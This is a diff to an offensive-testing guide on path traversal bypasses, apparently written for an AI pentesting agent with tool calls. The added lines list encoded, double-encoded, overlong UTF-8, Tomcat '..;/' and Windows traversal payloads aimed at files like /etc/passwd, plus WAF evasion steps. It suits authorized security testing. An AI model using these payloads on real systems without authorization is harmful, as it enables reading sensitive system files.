@@ -86,14 +86,27 @@ Improper file path handling and dynamic inclusion enable sensitive file disclosu
 
 ### Path Traversal Bypasses
 
-**Encodings**
+**Encodings & Normalization**
+- Single URL-encoding of dots: `%2e%2e/` or `%2e%2e%2f` to bypass standard `../` string matchers.
+- Double URL-encoding: `%252e%252e%252f` (double encoded dots and slash) and `..%252f` for multi-tier reverse proxies that decode paths before passing upstream.
+- Semicolon matrix delimiters (Tomcat / Spring Boot): `..;/` (e.g. `/static/..;/..;/etc/passwd`), exploiting Tomcat parsing of matrix path parameters `;jsessionid=...` which strips semicolons while Spring interprets `..` segments.
+- Overlong UTF-8: `..%c0%af` for platforms decoding malformed multibyte sequences to `/`.
 - Single/double URL-encoding, mixed case, UTF-16 or Unicode conversion only when present in the stack, and path normalization oddities
 
-**Mixed Separators**
-- `/` and `\\` on Windows; `//` and `\\\\` collapse differences across frameworks
+**Mixed Separators & Dot Tricks**
+- `/` and `\\` on Windows; `//` and `\\\\` collapse differences across frameworks.
+- Nested strip bypass: `....//` and `....\/` (recursive stripping of `../` leaves `../` intact).
+- Trailing dots and spaces on Windows: `..\..\boot.ini.` or `win.ini::$DATA`.
 
-**Dot Tricks**
-- `....//` (double dot folding), trailing dots (Windows), trailing slashes, appended valid extension
+**WAF Evasion & Tool Automation**
+- When edge firewalls block traversal sequences:
+  ```json
+  generate_waf_evasion_variants(
+    payload="../../etc/passwd",
+    vulnerability_type="path_traversal"
+  )
+  ```
+- Use `fuzz_parameter(request_id="...", parameter_name="...", vulnerability_classes=["lfi"])` to evaluate baseline differentials across all traversal variants automatically.
 
 **Absolute Path Injection**
 - Bypass joins by supplying a rooted path
